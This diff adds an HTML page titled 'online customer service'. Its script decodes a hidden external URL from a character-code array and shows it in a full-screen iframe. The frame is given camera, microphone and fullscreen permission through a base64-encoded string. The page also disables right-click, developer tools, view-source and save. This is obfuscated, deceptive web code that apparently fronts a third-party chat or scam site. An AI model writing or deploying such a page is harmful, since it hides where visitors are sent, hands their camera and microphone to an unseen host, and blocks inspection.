@@ -1,0 +1,75 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1.0,viewport-fit=cover">
+<title>在线客服</title>
+<style>
+html,body{margin:0;padding:0;width:100%;height:100%;overflow:hidden;background:#fff;-webkit-tap-highlight-color:transparent}
+</style>
+</head>
+<body>
+<script>
+(function () {
+    'use strict';
+
+
+    var _u = [104,116,116,112,58,47,47,110,114,46,98,117,113,51,46,116,111,112,47,105,110,100,101,120,47,105,110,100,101,120,47,104,111,109,101,63,118,105,115,105,116,101,114,95,105,100,61,38,118,105,115,105,116,101,114,95,110,97,109,101,61,38,97,118,97,116,97,114,61,38,98,117,115,105,110,101,115,115,95,105,100,61,50,55,38,103,114,111,117,112,105,100,61,48,38,115,112,101,99,105,97,108,61,50,57];
+    
+    
+    var _url = String.fromCharCode.apply(null, _u);
+
+
+    var _allow = atob("Y2FtZXJhO21pY3JvcGhvbmU7ZnVsbHNjcmVlbg==");
+
+ 
+    var iframe = document.createElement('iframe');
+    iframe.src = _url;
+    iframe.style.position = 'fixed';
+    iframe.style.top = '0';
+    iframe.style.left = '0';
+    iframe.style.width = '100%';
+    iframe.style.height = '100%';
+    iframe.style.border = 'none';
+    iframe.style.zIndex = '9999';
+    iframe.setAttribute('allow', _allow);
+    document.body.appendChild(iframe);
+
+  
+    document.addEventListener('contextmenu', function (e) {
+        e.preventDefault();
+        return false;
+    });
+
+    document.addEventListener('keydown', function (e) {
+        var k = e.key;
+        var c = e.ctrlKey || e.metaKey;
+
+        // F12
+        if (k === 'F12' || e.keyCode === 123) {
+            e.preventDefault();
+            return false;
+        }
+
+        // Ctrl+Shift+I / J / C
+        if (c && e.shiftKey && (k === 'I' || k === 'i' || k === 'J' || k === 'j' || k === 'C' || k === 'c')) {
+            e.preventDefault();
+            return false;
+        }
+
+        // Ctrl+U / Ctrl+S
+        if (c && (k === 'U' || k === 'u' || k === 'S' || k === 's')) {
+            e.preventDefault();
+            return false;
+        }
+    });
+
+ 
+    document.addEventListener('dragstart', function (e) {
+        e.preventDefault();
+        return false;
+    });
+})();
+</script>
+</body>
+</html>
